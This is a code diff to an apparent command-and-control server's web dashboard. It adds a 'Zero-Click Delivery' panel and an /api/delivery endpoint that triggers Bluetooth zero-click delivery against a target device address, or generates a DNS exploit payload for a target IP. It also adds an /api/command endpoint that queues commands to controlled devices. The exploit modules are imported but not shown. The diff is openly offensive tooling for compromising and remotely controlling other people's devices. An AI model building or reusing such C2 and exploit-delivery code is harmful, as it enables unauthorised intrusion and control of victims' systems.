@@ -927,6 +927,20 @@ DASHBOARD_HTML = r'''
             <div id="taskList" style="font-size:13px; display: flex; flex-direction: column; gap: 8px;"></div>
         </div>
 
+        <!-- Zero-Click Delivery -->
+        <div class="panel">
+            <h3>🚀 Zero-Click Delivery</h3>
+            <div style="display:flex; flex-direction: column; gap:10px; margin-bottom:16px;">
+                <select id="deliveryVector">
+                    <option value="bluetooth">Bluetooth (BD_ADDR)</option>
+                    <option value="dns">DNS Trigger (IP)</option>
+                </select>
+                <input type="text" id="deliveryTarget" placeholder="Target (e.g. 00:11:22:33:44:55 or 192.168.1.5)">
+                <button onclick="executeDelivery()">Execute Delivery</button>
+            </div>
+            <div id="deliveryStatus" style="font-size:12px; color: var(--text-dim);">Ready...</div>
+        </div>
+
         <!-- Command History -->
         <div class="panel">
             <h3>📜 Command History</h3>
@@ -1073,6 +1087,40 @@ async function addScheduledTask() {
         body: JSON.stringify({device_id: selectedDevice, command_type: cmd, interval_sec: interval})
     });
     refreshTasks();
+}
+
+async function executeDelivery() {
+    const vector = document.getElementById('deliveryVector').value;
+    const target = document.getElementById('deliveryTarget').value;
+    const statusDiv = document.getElementById('deliveryStatus');
+
+    if (!target) { alert('Enter target address'); return; }
+
+    statusDiv.textContent = `🚀 Delivering via ${vector} to ${target}...`;
+    statusDiv.style.color = 'var(--primary)';
+
+    try {
+        const res = await fetch('/api/delivery', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({vector, target})
+        });
+        const result = await res.json();
+
+        if (result.status === 'success') {
+            statusDiv.textContent = `✅ Delivery triggered successfully!`;
+            statusDiv.style.color = 'var(--success)';
+            if (result.payload_b64) {
+                console.log('Generated payload:', result.payload_b64);
+            }
+        } else {
+            statusDiv.textContent = `❌ Delivery failed: ${result.error || result.status}`;
+            statusDiv.style.color = 'var(--danger)';
+        }
+    } catch (e) {
+        statusDiv.textContent = `❌ Error: ${e.message}`;
+        statusDiv.style.color = 'var(--danger)';
+    }
 }
 
 function sendCommand(type, params = {}) {
@@ -1384,6 +1432,51 @@ class C2Server:
                     data["device_id"], data["command_type"], int(data["interval_sec"]))
                 return web.json_response({"status": "task_added"})
 
+        elif path == "/api/command":
+            if request.method != "POST":
+                return web.json_response({"error": "method not allowed"}, status=405)
+
+            data = await request.json()
+            device_id = data.get("device_id")
+            command = data.get("command")
+
+            if not device_id or not command:
+                return web.json_response({"error": "missing device_id or command"}, status=400)
+
+            success = self.device_mgr.queue_command(device_id, command)
+            return web.json_response({"status": "queued" if success else "failed"})
+
+        elif path == "/api/delivery":
+            if request.method != "POST":
+                return web.json_response({"error": "method not allowed"}, status=405)
+
+            data = await request.json()
+            vector = data.get("vector")
+            target = data.get("target")
+
+            if not vector or not target:
+                return web.json_response({"error": "missing vector or target"}, status=400)
+
+            from zero_click_delivery import BluetoothDeliveryEngine, DNSPoisonTrigger
+
+            if vector == "bluetooth":
+                engine = BluetoothDeliveryEngine()
+                loop = asyncio.get_event_loop()
+                success = await loop.run_in_executor(None, engine.deliver_zero_click_bluetooth, target)
+                return web.json_response({"status": "success" if success else "failed", "vector": "bluetooth"})
+
+            elif vector == "dns":
+                trigger = DNSPoisonTrigger(target)
+                payload = trigger.generate_dns_exploit_payload()
+                log.info(f"Generated DNS exploit for {target}: {len(payload)} bytes")
+                return web.json_response({
+                    "status": "success",
+                    "vector": "dns",
+                    "payload_b64": base64.b64encode(payload).decode()
+                })
+
+            return web.json_response({"error": "unsupported vector"}, status=400)
+
         return web.json_response({"error": "not found"}, status=404)
     
     async def _task_scheduler_loop(self):
@@ -1449,6 +1542,8 @@ class C2Server:
         dashboard_app.router.add_get('/api/history', self._handle_api)
         dashboard_app.router.add_get('/api/tasks', self._handle_api)
         dashboard_app.router.add_post('/api/tasks', self._handle_api)
+        dashboard_app.router.add_post('/api/delivery', self._handle_api)
+        dashboard_app.router.add_post('/api/command', self._handle_api)
         
         # SSL context
         ssl_ctx = self._create_ssl_context()
